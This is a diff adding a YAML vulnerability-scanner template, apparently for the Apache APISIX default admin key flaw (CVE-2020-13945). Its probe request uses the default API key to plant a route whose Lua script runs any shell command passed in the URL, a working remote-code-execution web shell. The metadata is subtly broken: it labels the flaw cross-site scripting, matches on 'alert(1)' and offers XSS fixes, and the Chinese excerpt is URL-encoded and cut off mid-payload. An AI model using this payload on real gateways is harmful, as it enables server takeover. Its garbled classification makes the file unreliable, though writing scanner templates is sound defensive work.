@@ -1,0 +1,139 @@
+Id:
+VulnIde: 'vuln-Tss-5216'
+Name: 'ApacheAPISIX默认密钥漏洞(CVE-2020-13945)'
+CVEId: 'CVE-2020-13945'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/apisix/admin/routes'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+      X-API-KEY: edd1c9f034335f136f87ad84b625c8f1
+      Content-Type: application/json
+    PostData: |-
+      {
+      "uri": "/attack",
+      "script": "local _M = {} \n function _M.access(conf, ctx) \n local os = require('os')\n local args = assert(ngx.req.get_uri_args()) \n local f = assert(io.popen(args.cmd, 'r'))\n local s = assert(f:read('*a'))\n ngx.say(s)\n f:close()  \n end \nreturn _M",
+      "upstream": {
+      "type": "roundrobin",
+      "nodes": {
+      "example.com:80": 1
+      }
+      }
+      }
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ApacheAPISIX默认密钥漏洞(CVE-2020-13945)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EApache APISIX 默认密钥漏洞(CVE-2020-13945)%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3EApache APISIX 是一个动态、实时、高性能的 API 网关，基于 Nginx 网络库和 etcd 实现， 提供负载均衡、动态上游、灰度发布、服务熔断、身份认证、可观测性等丰富的流量管理功能。当使用者开启了Admin API，没有配置相应的IP访问策略，且没有修改配置文件Token的情况下，通过攻击管理员接口，即可使用script参数来插入任意LUA脚本并执行。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3EApache APISIX 1.2—1.5%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Ehunterapp.name="APISIX"%3C/li%3E
+  %3Cli%3E特征%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718531993323610.png" alt="image"%3E%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718531993896839.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Cp%3E利用默认Token增加一个恶意的router，其中包含恶意LUA脚本：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /apisix/admin/routes HTTP/1.1
+  Host: xx.xx.xx.xx
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Accept-Language: en
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+  Connection: close
+  X-API-KEY: edd1c9f034335f136f87ad84b625c8f1
+  Content-Type: application/json
+  Content-Length: 406
+  {
+   "uri": "/attack",
+  "script": "local _M = {} \n function _M.access(co
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-7910）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107910
+  https://www.yuque.com/xiaokp7/ocvun2/sz75upt9woezyc2g
+  https://www.yuque.com/xiaokp7/ocvun2/sz75upt9woezyc2g%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718531993323610.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ApacheAPISIX默认密钥漏洞(CVE-2020-13945)
+    Description: |
+      【语料描述】ApacheAPISIX默认密钥漏洞(CVE-2020-13945)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EApache APISIX 默认密钥漏洞(CVE-2020-13945)%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3EApache APISIX 是一个动态、实时、高性能的 API 网关，基于 Nginx 网络库和 etcd 实现， 提供负载均衡、动态上游、灰度发布、服务熔断、身份认证、可观测性等丰富的流量管理功能。当使用者开启了Admin API，没有配置相应的IP访问策略，且没有修改配置文件Token的情况下，通过攻击管理员接口，即可使用script参数来插入任意LUA脚本并执行。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3EApache APISIX 1.2—1.5%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Ehunterapp.name="APISIX"%3C/li%3E
+      %3Cli%3E特征%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718531993323610.png" alt="image"%3E%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718531993896839.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Cp%3E利用默认Token增加一个恶意的router，其中包含恶意LUA脚本：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /apisix/admin/routes HTTP/1.1
+      Host: xx.xx.xx.xx
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Accept-Language: en
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+      Connection: close
+      X-API-KEY: edd1c9f034335f136f87ad84b625c8f1
+      Content-Type: application/json
+      Content-Length: 406
+      {
+       "uri": "/attack",
+      "script": "local _M = {} \n function _M.access(co
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-7910）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-7910)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-7910). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
